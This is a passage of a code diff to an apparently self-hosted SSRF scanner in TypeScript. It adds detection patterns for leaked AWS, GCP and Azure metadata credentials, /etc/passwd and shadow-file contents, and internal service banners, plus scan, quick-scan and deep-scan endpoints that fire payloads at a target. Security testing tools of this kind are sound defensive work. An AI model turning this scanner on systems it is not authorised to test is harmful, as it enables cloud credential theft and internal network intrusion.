+      { pattern: /"token"\s*:\s*"FQo[^"]+/i, desc: 'Session Token' },
     ];
-    
-    for (const pattern of awsPatterns) {
-      if (pattern.test(body)) {
+
+    for (const ap of awsPatterns) {
+      if (ap.pattern.test(body)) {
         return {
-          isVulnerable: true,
-          evidence: `AWS metadata detected: ${body.match(pattern)?.[0]?.substring(0, 50)}`,
-          confidence: 0.95
+          detected: true,
+          confidence: 0.97,
+          evidence: `AWS Metadata: ${ap.desc} detected - ${body.match(ap.pattern)?.[0]?.substring(0, 60)}`
         };
       }
     }
-    
-    // GCP metadata patterns
+
+    // GCP Metadata Patterns
     const gcpPatterns = [
-      /\d{12}/,  // Project numbers
-      /projects\/\d+/,  // Project paths
-      /service-account/,
-      /access_token/,
+      { pattern: /projects\/\d+(?:-[\w]+)?/i, desc: 'Project ID/Number' },
+      { pattern: /"scopes"\s*:\s*\[[^\]]+\]/i, desc: 'OAuth Scopes' },
+      { pattern: /"email"\s*:\s*"[^"]*@[^"]+\.gserviceaccount\.com"/i, desc: 'Service Account Email' },
+      { pattern: /ya29\.[a-zA-Z0-9_-]+/i, desc: 'OAuth2 Token' },
+      { pattern: /"access_token"\s*:\s*"ya29/i, desc: 'Access Token Field' },
+      { pattern: /"expires_in"\s*:\s*\d+/i, desc: 'Token Expiry' },
+      { pattern: /"token_type"\s*:\s*"Bearer"/i, desc: 'Token Type' },
     ];
-    
-    for (const pattern of gcpPatterns) {
-      if (pattern.test(body) && payload.targetHost.includes('metadata')) {
+
+    for (const gp of gcpPatterns) {
+      if (gp.pattern.test(body)) {
         return {
-          isVulnerable: true,
-          evidence: `Cloud metadata pattern found`,
-          confidence: 0.9
+          detected: true,
+          confidence: 0.95,
+          evidence: `GCP Metadata: ${gp.desc} detected`
         };
       }
     }
-    
-    // Azure metadata patterns
-    if (body.includes('"name"') && body.includes('"location"') && body.includes('"subscriptionId"')) {
-      return {
-        isVulnerable: true,
-        evidence: 'Azure metadata format detected',
-        confidence: 0.9
-      };
-    }
-    
-    // File content patterns
-    const filePatterns = [
-      /root:.*:\/bin\/bash/,  // /etc/passwd format
-      /127\.0\.0\.1\s+localhost/,  // /etc/hosts
-      /nameserver/,  // resolv.conf
-      /PATH=/,  // Environment variable
-      /BOOT.INI/,  // Windows boot.ini
-      /\[fonts\]/,  // Windows win.ini section header
+
+    // Azure Metadata Patterns
+    const azurePatterns = [
+      { pattern: /"name"\s*:\s*"[^"]+",\s*\n\s*"location"\s*:\s*"[^"]+"/im, desc: 'VM Name & Location' },
+      { pattern: /"subscriptionId"\s*:\s*"[^"]{20,}"/i, desc: 'Subscription ID' },
+      { pattern: /"resourceGroupName"\s*:\s*"[^"]+"/i, desc: 'Resource Group' },
+      { pattern: /"vmId"\s*:\s*"[a-f0-9-]{36}"/i, desc: 'VM UUID' },
+      { pattern: /"access_token"\s*:\s*"eyJ[a-zA-Z0-9_-]+/i, desc: 'JWT Token' },
+      { pattern: /"expires_on"\s*:\s*"\d+"/i, desc: 'Token Expiry' },
     ];
-    
-    for (const pattern of filePatterns) {
-      if (pattern.test(body)) {
+
+    for (const azp of azurePatterns) {
+      if (azp.pattern.test(body)) {
         return {
-          isVulnerable: true,
-          evidence: `File content pattern: ${body.match(pattern)?.[0]?.substring(0, 50)}`,
-          confidence: 0.92
+          detected: true,
+          confidence: 0.95,
+          evidence: `Azure Metadata: ${azp.desc} detected`
         };
       }
     }
-    
-    // Service-specific responses
-    if (payload.targetPort === 6379 && (body.includes('redis_version') || body.includes('# Server'))) {
-      return {
-        isVulnerable: true,
-        evidence: 'Redis service response detected',
-        confidence: 0.95
-      };
-    }
-    
-    if (payload.targetPort === 3306 && (body.includes('mysql') || body.includes('5.'))) {
-      return {
-        isVulnerable: true,
-        evidence: 'MySQL-like response detected',
-        confidence: 0.9
-      };
-    }
-    
-    if (payload.targetPort === 9200 && (body.includes('cluster_name') || body.includes('"name"'))) {
-      return {
-        isVulnerable: true,
-        evidence: 'Elasticsearch response detected',
-        confidence: 0.9
-      };
-    }
-    
-    // Timing analysis for blind SSRF
-    if (response.timeMs > 8000) {
-      return {
-        isVulnerable: true,
-        evidence: `Slow response (${response.timeMs}ms) suggests internal connection attempt`,
-        confidence: 0.55
-      };
-    }
-    
-    // Status code analysis
-    if (response.status === 200 && payload.category !== 'header-based') {
-      // Successful request to potentially sensitive target
-      if (body.length > 50 && !body.toLowerCase().includes('error')) {
+
+    // Generic cloud indicators
+    if (body.includes('meta-data') || body.includes('metadata')) {
+      if (body.length > 50 && body.includes('iam') || body.includes('security-credentials')) {
         return {
-          isVulnerable: true,
-          evidence: `Successful response (200 OK) with ${body.length} bytes`,
-          confidence: 0.6
+          detected: true,
+          confidence: 0.85,
+          evidence: 'Cloud metadata structure detected (IAM/credentials reference)'
         };
       }
     }
+
+    return { detected: false, confidence: 0, evidence: '' };
+  }
+
+  /**
+   * Detect file content in response (for file:// protocol)
+   */
+  private detectFileContent(body: string): { detected: boolean; confidence: number; evidence: string } {
     
-    // Redirect following indicates potential SSRF
-    if ([301, 302, 303, 307, 308].includes(response.status)) {
-      const location = response.headers.get('location');
-      if (location && (location.includes('127.0.0.1') || location.includes('localhost') || location.includes('169.254'))) {
+    // Unix/Linux file patterns
+    const unixFilePatterns = [
+      { pattern: /^root:.*:0:0:.*:\/root:\/bin\/bash/m, desc: '/etc/passwd root entry' },
+      { pattern: /^[\w-]+:x:\d+:\d+:.*$/m, desc: 'passwd format line' },
+      { pattern: /\/bin\/bash|\/bin\/sh|\/usr\/sbin\/nologin|\/bin\/false/, desc: 'Shell paths' },
+      { pattern: /^127\.0\.0\.1\s+localhost/m, desc: '/etc/hosts localhost' },
+      { pattern: /^::1\s+localhost/m, desc: '/etc/hosts IPv6' },
+      { pattern: /^nameserver\s+\d+\.\d+\.\d+\.\d+/m, desc: 'resolv.conf nameserver' },
+      { pattern: /^PATH=/m, desc: 'Environment variable' },
+      { pattern: /^HOME=/m, desc: 'HOME variable' },
+      { pattern: /^[A-Z_]+=[\/\w.:]+/m, desc: 'Env var format' },
+    ];
+
+    for (const fp of unixFilePatterns) {
+      if (fp.pattern.test(body)) {
         return {
-          isVulnerable: true,
-          evidence: `Redirect to internal address: ${location}`,
-          confidence: 0.85
+          detected: true,
+          confidence: 0.95,
+          evidence: `File content: ${fp.desc}`
         };
       }
     }
+
+    // Windows file patterns
+    const windowsFilePatterns = [
+      { pattern: /\[fonts\]/i, desc: 'win.ini fonts section' },
+      { pattern: /\[extensions\]/i, desc: 'system.ini extensions' },
+      { pattern: /for 16-bit app support/i, desc: 'system.ini legacy text' },
+      { pattern: /BOOT\.INI/i, desc: 'boot.ini reference' },
+    ];
+
+    for (const wp of windowsFilePatterns) {
+      if (wp.pattern.test(body)) {
+        return {
+          detected: true,
+          confidence: 0.92,
+          evidence: `File content: ${wp.desc}`
+        };
+      }
+    }
+
+    // Shadow file patterns (higher privilege)
+    if (/^root:[!$6]$/.test(body) || /^\$[156]\$/.test(body)) {
+      return {
+        detected: true,
+        confidence: 0.98,
+        evidence: 'Password hash format detected (shadow file)'
+      };
+    }
+
+    return { detected: false, confidence: 0, evidence: '' };
+  }
+
+  /**
+   * Detect service fingerprints in response
+   */
+  private detectServiceFingerprint(
+    body: string,
+    port?: number
+  ): { detected: boolean; confidence: number; evidence: string } {
     
-    return { isVulnerable: false, evidence: '', confidence: 0 };
+    // Redis
+    if (body.includes('redis_version') || body.includes('# Server') || body.includes('# Clients')) {
+      return {
+        detected: true,
+        confidence: 0.97,
+        evidence: `Redis server response: ${body.substring(0, 100)}`
+      };
+    }
+
+    // MySQL
+    if (body.includes('mysql') || (/\d\.\d+\.\d+/.test(body) && body.includes('host'))) {
+      return {
+        detected: true,
+        confidence: 0.92,
+        evidence: `MySQL-like response detected`
+      };
+    }
+
+    // PostgreSQL
+    if (body.includes('postgresql') || body.includes('3.0') || body.includes('authentication')) {
+      return {
+        detected: true,
+        confidence: 0.90,
+        evidence: `PostgreSQL-like response detected`
+      };
+    }
+
+    // Elasticsearch
+    if (body.includes('cluster_name') || body.includes('"version"') && body.includes('lucene')) {
+      return {
+        detected: true,
+        confidence: 0.94,
+        evidence: `Elasticsearch cluster response`
+      };
+    }
+
+    // Prometheus
+    if (body.includes('prometheus') || body.includes('alertmanager') || body.includes('tsdb')) {
+      return {
+        detected: true,
+        confidence: 0.92,
+        evidence: `Prometheus monitoring response`
+      };
+    }
+
+    // Consul
+    if (body.includes('consul') || (body.includes('services') && body.includes('nodes'))) {
+      return {
+        detected: true,
+        confidence: 0.90,
+        evidence: `Consul service discovery response`
+      };
+    }
+
+    // etcd
+    if (body.includes('etcdserver') || body.includes('cluster') && body.includes('members')) {
+      return {
+        detected: true,
+        confidence: 0.90,
+        evidence: `etcd key-value store response`
+      };
+    }
+
+    // SMTP
+    if (/^220/.test(body) && (body.includes('SMTP') || body.includes('ESMTP') || body.includes('Postfix') || body.includes('Sendmail'))) {
+      return {
+        detected: true,
+        confidence: 0.88,
+        evidence: `SMTP server banner: ${body.substring(0, 80)}`
+      };
+    }
+
+    // FTP
+    if (/^220/.test(body) && (body.includes('FTP') || body.includes('vsftpd') || body.includes('FileZilla'))) {
+      return {
+        detected: true,
+        confidence: 0.88,
+        evidence: `FTP server response: ${body.substring(0, 80)}`
+      };
+    }
+
+    // Generic service response (non-HTML content that isn't an error page)
+    if (body.length > 10 && !body.toLowerCase().includes('<html') && !body.toLowerCase().includes('<!doctype')) {
+      if (!body.toLowerCase().includes('error') && !body.toLowerCase().includes('not found')) {
+        return {
+          detected: true,
+          confidence: 0.65,
+          evidence: `Non-HTML service response (${body.length} bytes)`
+        };
+      }
+    }
+
+    return { detected: false, confidence: 0, evidence: '' };
+  }
+
+  /**
+   * Detect malicious redirect targets
+   */
+  private detectMaliciousRedirect(location: string): { detected: boolean; confidence: number; evidence: string } {
+    if (!location) return { detected: false, confidence: 0, evidence: '' };
+
+    const dangerousTargets = [
+      /127\.0\.0\.1/,
+      /localhost/i,
+      /169\.254\.169\.254/,
+      /10\.\d+\.\d+\.\d+/,
+      /172\.(1[6-9]|2\d|3[01])\.\d+\.\d+/,
+      /192\.168\.\d+\.\d+/,
+      /0x7f000001/,
+      /\[::1\]/,
+      /metadata\.(google|azure|amazon|alibaba)\.*/i,
+    ];
+
+    for (const dt of dangerousTargets) {
+      if (dt.test(location)) {
+        return {
+          detected: true,
+          confidence: 0.90,
+          evidence: `Redirect to internal/sensitive target: ${location.substring(0, 100)}`
+        };
+      }
+    }
+
+    return { detected: false, confidence: 0, evidence: '' };
   }
 
   /**
@@ -693,9 +1860,226 @@ class SSRFScanner {
       /admin/i,
       /dashboard/i,
       /management/i,
+      /private/i,
+      /staging/i,
+      /development/i,
     ];
-    
+
     return internalIndicators.some(p => p.test(body));
+  }
+
+  /**
+   * Analyze errors for SSRF indicators
+   */
+  private analyzeErrorForSSRF(
+    error: unknown,
+    payload: SsrfTestPayload,
+    responseTime: number,
+    baseline?: BaselineResult
+  ): { isVulnerable: boolean; confidence: number; evidence: string; detectionMethod: SSRFTestResult['detectionMethod'] } {
+    
+    const errorMsg = error instanceof Error ? error.message : String(error);
+    
+    // Connection refused = we reached the host but port was closed
+    if (errorMsg.includes('Connection refused') || errorMsg.includes('ECONNREFUSED')) {
+      return {
+        isVulnerable: true,
+        confidence: 0.70,
+        evidence: `Connection refused to ${payload.targetHost}:${payload.targetPort || 80} - host reachable`,
+        detectionMethod: 'error-message'
+      };
+    }
+
+    // Connection reset = host exists
+    if (errorMsg.includes('Connection reset') || errorMsg.includes('ECONNRESET')) {
+      return {
+        isVulnerable: true,
+        confidence: 0.68,
+        evidence: `Connection reset by ${payload.targetHost} - host reachable`,
+        detectionMethod: 'error-message'
+      };
+    }
+
+    // Timeout on internal target could mean slow service
+    if (errorMsg.includes('abort') || errorMsg.includes('timeout') || errorMsg.includes('AbortError')) {
+      if (payload.isBlind && responseTime > (payload.expectedDelayMs || 5000) * 0.6) {
+        return {
+          isVulnerable: true,
+          confidence: 0.72,
+          evidence: `Timeout after ${responseTime}ms - possible slow internal service`,
+          detectionMethod: 'timing'
+        };
+      }
+    }
+
+    // DNS resolution failure for known-good addresses is interesting
+    if (errorMsg.includes('ENOTFOUND') || errorMsg.includes('DNS')) {
+      // These are expected for some bypass techniques
+      return {
+        isVulnerable: false,
+        confidence: 0,
+        evidence: '',
+        detectionMethod: 'error-message'
+      };
+    }
+
+    return { isVulnerable: false, confidence: 0, evidence: '', detectionMethod: 'error-message' };
+  }
+
+  /**
+   * Main scan execution method
+   */
+  async scan(request: ScanRequest): Promise<ScanResult> {
+    const startTime = Date.now();
+    
+    try {
+      console.log(`[SSRF Scanner] Starting scan: ${request.target}`);
+      
+      // Parse target URL
+      let targetUrl: URL;
+      try {
+        targetUrl = new URL(request.target);
+      } catch {
+        throw new Error(`Invalid target URL: ${request.target}`);
+      }
+
+      // Configure options
+      this.timeout = request.timeout || 15000;
+      this.delayThreshold = request.delayThreshold || 5000;
+
+      // Step 1: Establish baseline
+      console.log('[SSRF Scanner] Establishing baseline response...');
+      const baseline = await this.establishBaseline(
+        request.target,
+        request.method || 'GET',
+        request.headers
+      );
+      console.log(`[SSRF Scanner] Baseline: ${baseline.responseTimeMs}ms, Status: ${baseline.statusCode}, Body: ${baseline.bodyLength} bytes`);
+
+      // Step 2: Select payloads to test
+      let payloadsToTest = [...SSRF_PAYLOADS];
+      
+      if (request.scanTypes && request.scanTypes.length > 0) {
+        payloadsToTest = payloadsToTest.filter(p =>
+          request.scanTypes!.some(t => p.category.includes(t) || p.subcategory.includes(t))
+        );
+      }
+
+      // Prioritize critical payloads first
+      payloadsToTest.sort((a, b) => {
+        const severityOrder = { critical: 0, high: 1, medium: 2, low: 3, info: 4 };
+        return (severityOrder[a.severity] || 5) - (severityOrder[b.severity] || 5);
+      });
+
+      // Limit total payloads to prevent excessive scanning
+      payloadsToTest = payloadsToTest.slice(0, 100);
+
+      console.log(`[SSRF Scanner] Testing ${payloadsToTest.length} payloads`);
+
+      // Step 3: Extract parameters to test
+      const paramsToTest = this.extractParameters(targetUrl, request.params);
+      
+      // If no params found, use common parameter names
+      const testParams = paramsToTest.length > 0 
+        ? paramsToTest 
+        : [{ name: 'url', value: '' }, { name: 'target', value: '' }, { name: 'uri', value: '' }, { name: 'path', value: '' }, { name: 'dest', value: '' }, { name: 'redirect', value: '' }, { name: 'callback', value: '' }, { name: 'return_to', value: '' }, { name: 'next', value: '' }, { name: 'link', value: '' }];
+
+      // Step 4: Execute tests
+      const testResults: SSRFTestResult[] = [];
+      const vulnerabilities: Vulnerability[] = [];
+
+      for (const param of testParams.slice(0, 3)) { // Max 3 params to prevent excessive tests
+        for (const payload of payloadsToTest) {
+          const result = await this.executeSSRFTest(
+            request.target,
+            param.name,
+            param.value,
+            payload,
+            request.method || 'GET',
+            request.headers,
+            baseline
+          );
+          
+          testResults.push(result);
+
+          if (result.isVulnerable && result.confidence >= 0.5) {
+            vulnerabilities.push({
+              id: `ssrf-${Date.now()}-${Math.random().toString(36).substr(2, 9)}`,
+              type: 'ssrf',
+              subtype: `${payload.category}/${payload.subcategory}`,
+              parameter: param.name,
+              payload: payload.payload,
+              evidence: result.evidence,
+              confidence: result.confidence,
+              severity: payload.severity,
+              targetAccessed: payload.targetHost,
+              remediation: this.getRemediation(payload.category),
+              requestUrl: result.url,
+              responseSnippet: result.bodySnippet?.substring(0, 500) || '',
+              responseTimeMs: result.responseTimeMs,
+              detectionMethod: result.detectionMethod,
+              timestamp: new Date().toISOString()
+            });
+          }
+
+          // Small delay to avoid overwhelming target
+          await new Promise(resolve => setTimeout(resolve, 50));
+        }
+      }
+
+      // Build result
+      const scanResult: ScanResult = {
+        success: true,
+        target: request.target,
+        timestamp: new Date().toISOString(),
+        duration: Date.now() - startTime,
+        vulnerabilities,
+        summary: this.calculateSummary(vulnerabilities),
+        scannedParameters: testParams.length,
+        testedPayloads: testResults.length,
+        baselineResponseTime: baseline.responseTimeMs,
+        testResults: testResults.filter(r => r.isVulnerable || r.error) // Include interesting results
+      };
+
+      console.log(`[SSRF Scanner] Scan complete: ${vulnerabilities.length} vulnerabilities found`);
+      
+      return scanResult;
+
+    } catch (error) {
+      console.error(`[SSRF Scanner] Scan error:`, error);
+      return {
+        success: false,
+        target: request.target,
+        timestamp: new Date().toISOString(),
+        duration: Date.now() - startTime,
+        vulnerabilities: [],
+        summary: { totalVulns: 0, critical: 0, high: 0, medium: 0, low: 0, info: 0 },
+        scannedParameters: 0,
+        testedPayloads: 0,
+        baselineResponseTime: 0,
+        testResults: [],
+        error: error instanceof Error ? error.message : 'Unknown error'
+      };
+    }
+  }
+
+  /**
+   * Extract parameters from URL
+   */
+  private extractParameters(url: URL, customParams?: Record<string, string>): Array<{ name: string; value: string }> {
+    const params: Array<{ name: string; value: string }> = [];
+    
+    url.searchParams.forEach((value, name) => {
+      params.push({ name, value });
+    });
+    
+    if (customParams) {
+      Object.entries(customParams).forEach(([name, value]) => {
+        params.push({ name, value: String(value) });
+      });
+    }
+    
+    return params;
   }
 
   /**
@@ -717,30 +2101,39 @@ class SSRFScanner {
    */
   private getRemediation(category: string): string {
     const remediations: Record<string, string> = {
-      'localhost': 'Block requests to localhost/private IPs. Use allowlists for allowed domains/IPs.',
-      'loopback': 'Implement IP validation to reject loopback addresses. Use proper URL parsing libraries.',
-      'ipv6-loopback': 'Block IPv6 loopback (::1) and unspecified (::) addresses.',
-      'private-network': 'Block RFC 1918 private ranges (10.x, 172.16-31.x, 192.168.x). Use network-level filtering.',
-      'cloud-metadata': 'Block access to link-local (169.254.x.x) and cloud metadata endpoints at network level.',
-      'protocol-smuggling': 'Allow only http/https protocols. Block file://, gopher://, dict:// and other dangerous schemes.',
-      'bypass': 'Use strict URL validation. Normalize URLs before processing. Implement defense-in-depth.',
-      'dns-rebinding': 'Implement DNS pinning. Resolve DNS once and use the resolved IP for all checks.',
-      'redirect': 'Disable automatic redirect following for user-supplied URLs. Validate final destination.',
-      'header-based': 'Never use client-supplied headers for routing decisions. Strip untrusted headers.'
+      'localhost': 'Block requests to localhost/private IPs (127.0.0.1, ::1, 0.0.0.0). Use allowlists for allowed domains/IPs.',
+      'loopback': 'Implement strict IP validation to reject all loopback address variations. Use proper URL parsing libraries that handle edge cases.',
+      'ipv6-loopback': 'Block IPv6 loopback (::1), unspecified (::), and IPv4-mapped (::ffff:127.0.0.1) addresses at the network level.',
+      'private-network': 'Block RFC 1918 private ranges (10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16). Implement network-level filtering.',
+      'cloud-metadata': 'Block access to link-local (169.254.0.0/16) and cloud metadata endpoints. Use IMDSv2 for AWS with hop limit of 1. Disable metadata access at network level.',
+      'aws-metadata': 'Use AWS IMDSv2 (PUT token first). Set metadata hop limit to 1. Block 169.254.169.254 at security groups.',
+      'gcp-metadata': 'Block metadata.google.internal. Disable metadata API access if not needed. Use VPC Service Controls.',
+      'azure-metadata': 'Use Managed Identity with proper RBAC. Block 169.254.169.254 in NSG rules. Require MSI authentication.',
+      'internal-services': 'Segment internal networks. Use firewall rules to restrict inter-service communication. Implement mTLS.',
+      'bypass': 'Use strict URL validation with canonicalization. Normalize URLs before processing. Implement defense-in-depth with multiple validation layers.',
+      'protocol-smuggling': 'Allow only http/https protocols. Block file://, gopher://, dict://, ftp:// and other schemes. Validate protocol before making requests.',
+      'file-protocol': 'Never pass user input to file reading functions. Validate and sanitize URLs strictly.',
+      'redirect': 'Disable automatic redirect following for user-supplied URLs. Resolve and validate final destination before accessing.',
+      'dns-rebinding': 'Implement DNS pinning (resolve once, use resolved IP). Use allowlists. Consider time-based DNS validation.',
+      'header-based': 'Never use client-supplied headers (X-Forwarded-*, Host, etc.) for routing decisions. Strip untrusted headers.'
     };
     
-    return remediations[category] || 'Implement SSRF protection: validate URLs, use allowlists, block internal IPs, disable redirects.';
+    return remediations[category] || 'Implement comprehensive SSRF protection: validate URLs, use allowlists, block internal IPs/cloud metadata, disable redirects, use DNS pinning.';
   }
 
   /**
-   * Get payload stats
+   * Get payload statistics
    */
-  getPayloadStats(): { total: number; byCategory: Record<string, number> } {
+  getPayloadStats(): { total: number; byCategory: Record<string, number>; bySeverity: Record<string, number> } {
     const byCategory: Record<string, number> = {};
+    const bySeverity: Record<string, number> = {};
+    
     for (const payload of SSRF_PAYLOADS) {
       byCategory[payload.category] = (byCategory[payload.category] || 0) + 1;
+      bySeverity[payload.severity] = (bySeverity[payload.severity] || 0) + 1;
     }
-    return { total: SSRF_PAYLOADS.length, byCategory };
+    
+    return { total: SSRF_PAYLOADS.length, byCategory, bySeverity };
   }
 
   /**
@@ -759,6 +2152,7 @@ const scanner = new SSRFScanner();
 
 console.log('[SSRF Scanner] Starting server on port 3042...');
 console.log(`[SSRF Scanner] Total payloads loaded: ${scanner.getPayloadStats().total}`);
+console.log(`[SSRF Scanner] Categories: ${scanner.getScanTypes().join(', ')}`);
 
 serve({
   port: 3042,
@@ -776,16 +2170,20 @@ serve({
       return new Response(null, { status: 204, headers: corsHeaders });
     }
 
+    // Health check endpoint
     if (url.pathname === '/health') {
       return Response.json({
         status: 'ok',
         service: 'ssrf-scanner',
-        version: '1.0.0',
+        version: '2.0.0-production',
+        mode: 'production',
+        features: ['real-http-requests', 'timing-analysis', 'cloud-metadata-detection', 'service-fingerprinting'],
         payloadCount: scanner.getPayloadStats().total,
         timestamp: new Date().toISOString()
       }, { headers: corsHeaders });
     }
 
+    // Payload statistics
     if (url.pathname === '/api/stats') {
       return Response.json({
         success: true,
@@ -793,6 +2191,7 @@ serve({
       }, { headers: corsHeaders });
     }
 
+    // Available scan types
     if (url.pathname === '/api/types') {
       return Response.json({
         success: true,
@@ -800,6 +2199,7 @@ serve({
       }, { headers: corsHeaders });
     }
 
+    // Main scan endpoint
     if (url.pathname === '/api/scan' && req.method === 'POST') {
       return req.json().then(async (body: ScanRequest) => {
         if (!body.target) {
@@ -809,7 +2209,7 @@ serve({
           }, { status: 400, headers: corsHeaders });
         }
 
-        console.log(`[SSRF Scanner] Starting scan: ${body.target}`);
+        console.log(`[SSRF Scanner] Starting production scan: ${body.target}`);
         
         const result = await scanner.scan(body);
         
@@ -824,7 +2224,7 @@ serve({
       });
     }
 
-    // Quick scan - focus on critical targets
+    // Quick scan - focus on highest impact targets
     if (url.pathname === '/api/quick-scan' && req.method === 'POST') {
       return req.json().then(async (body: ScanRequest) => {
         if (!body.target) {
@@ -834,7 +2234,31 @@ serve({
           }, { status: 400, headers: corsHeaders });
         }
 
-        body.scanTypes = ['cloud-metadata', 'localhost', 'loopback'];
+        // Focus on most critical attack vectors
+        body.scanTypes = ['cloud-metadata', 'localhost', 'internal-services'];
+        
+        const result = await scanner.scan(body);
+        return Response.json(result, { headers: corsHeaders });
+      }).catch(() => {
+        return Response.json({
+          success: false,
+          error: 'Invalid JSON body'
+        }, { status: 400, headers: corsHeaders });
+      });
+    }
+
+    // Deep scan - comprehensive including bypass techniques
+    if (url.pathname === '/api/deep-scan' && req.method === 'POST') {
+      return req.json().then(async (body: ScanRequest) => {
+        if (!body.target) {
+          return Response.json({
+            success: false,
+            error: 'Target URL is required'
+          }, { status: 400, headers: corsHeaders });
+        }
+
+        // Run all scan types
+        delete body.scanTypes; // This will cause all types to be tested
         
         const result = await scanner.scan(body);
         return Response.json(result, { headers: corsHeaders });
@@ -849,9 +2273,10 @@ serve({
     return Response.json({
       success: false,
       error: 'Endpoint not found',
-      availableEndpoints: ['/health', '/api/stats', '/api/types', '/api/scan', '/api/quick-scan']
+      availableEndpoints: ['/health', '/api/stats', '/api/types', '/api/scan', '/api/quick-scan', '/api/deep-scan']
     }, { status: 404, headers: corsHeaders });
   }
 });
 
 console.log('[SSRF Scanner] Server ready at http://localhost:3042');
+console.log('[SSRF Scanner] Production mode enabled with real HTTP testing');
